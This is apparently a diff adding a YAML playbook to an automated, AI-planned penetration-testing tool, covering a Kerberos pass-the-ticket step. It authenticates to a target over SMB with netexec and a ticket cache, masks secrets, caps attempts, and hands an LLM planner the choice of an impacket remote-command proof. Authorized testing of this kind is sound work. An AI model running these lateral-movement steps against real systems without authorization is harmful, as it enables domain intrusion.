@@ -1,0 +1,98 @@
+id: ad-pass-the-ticket
+match:
+  goal_type: [exploit, post]
+  asset_type: [host, ip, service]
+  prior_state:
+    - target-authorization-confirmed
+notes: "Pass-the-ticket validation against authorized {host} using the Kerberos cache referenced only by the handle {ccache_path}. klist reads principals and expiry from the cache (never the ticket bytes); netexec then performs at most two Kerberos SMB authentication attempts with a delay and a repeated-failure stop. The cache path is a handle, not a secret; every line is masked so ticket blobs and hashes cannot be printed. Forging or renewing a ticket and any remote execution are planner decisions."
+vars:
+  - username
+  - domain
+  - ccache_path
+noise: 3
+entry: low-priv-creds
+produces:
+  - foothold
+reversible: false
+preconditions:
+  - target-authorization-confirmed
+  - kerberos-ccache-present
+  - smb-reachable
+steps:
+  - tool: bash
+    params:
+      command: |
+        for b in bash klist nxc netexec impacket-psexec psexec.py impacket-wmiexec wmiexec.py nmap; do
+          if command -v "$b" >/dev/null 2>&1; then
+            echo "tool_$b=present"
+          else
+            echo "tool_$b=absent"
+          fi
+        done
+        if ! command -v nxc >/dev/null 2>&1 && ! command -v netexec >/dev/null 2>&1; then
+          echo "skip=ad-pass-the-ticket missing=netexec"
+          exit 0
+        fi
+        command -v klist >/dev/null 2>&1 || echo "klist=absent cache_inspection=skipped"
+      guard_tools: "bash klist nxc netexec impacket-psexec psexec.py impacket-wmiexec wmiexec.py nmap"
+      max_attempts: 1
+      delay_seconds: 1
+    needs_llm: false
+    timeout_seconds: 15
+    continue_on_error: false
+    transport: proxy
+  - tool: bash
+    params:
+      command: |
+        mask_secret() {
+          sed -E 's/(\$krb5(tgs|asrep)\$)[^[:space:]]+/\1***masked***/g; s/([0-9A-Fa-f]{32,64})/***masked***/g; s/([Pp]assword[[:space:]]*[:=][[:space:]]*)[^[:space:]]+/\1***masked***/g'
+        }
+        if [ -z "{ccache_path}" ] || [ ! -r "{ccache_path}" ]; then
+          echo "ccache_handle=absent ptt=skipped"
+          exit 0
+        fi
+        if command -v klist >/dev/null 2>&1; then
+          KRB5CCNAME="{ccache_path}" timeout 20 klist -c "{ccache_path}" 2>&1 | mask_secret | head -n 20
+        else
+          echo "klist=absent cache_inspection=skipped"
+        fi
+        nx=""
+        for c in nxc netexec; do
+          command -v "$c" >/dev/null 2>&1 && { nx=$c; break; }
+        done
+        [ -n "$nx" ] || { echo "netexec=absent ptt=skipped"; exit 0; }
+        attempt=0
+        failures=0
+        max_attempts=2
+        delay_seconds=2
+        stop_after_failures=2
+        while [ "$attempt" -lt "$max_attempts" ]; do
+          attempt=$((attempt + 1))
+          out=$(KRB5CCNAME="{ccache_path}" timeout 45 "$nx" smb "{host}" -k --use-kcache -u "{username}" 2>&1)
+          printf '%s\n' "$out" | mask_secret | head -n 40
+          if printf '%s' "$out" | grep -qE 'Pwn3d!|STATUS_SUCCESS'; then
+            echo "ptt_validated=yes attempts=$attempt"
+            break
+          fi
+          failures=$((failures + 1))
+          if [ "$failures" -ge "$stop_after_failures" ]; then
+            echo "ptt_stopped=repeated_failures failures=$failures attempts=$attempt"
+            break
+          fi
+          sleep "$delay_seconds"
+        done
+        echo "ptt_done=attempts=$attempt failures=$failures max_attempts=$max_attempts delay_seconds=$delay_seconds"
+      max_attempts: 2
+      delay_seconds: 2
+      stop_after_failures: 2
+    needs_llm: false
+    timeout_seconds: 120
+    continue_on_error: true
+    transport: proxy
+  - tool: bash
+    params:
+      handoff: planner
+      objective: 'Use the masked pass-the-ticket validation for {host}. If ptt_validated=yes, decide whether one bounded non-persistent remote command proof (impacket with KRB5CCNAME={ccache_path}) is in scope and record the logon event as irreversible evidence; the cache stays a handle and is never copied into context. If ptt_validated=no, decide whether a renewed or different cache handle is worth one more bounded attempt.'
+    needs_llm: true
+    timeout_seconds: 1
+    continue_on_error: false
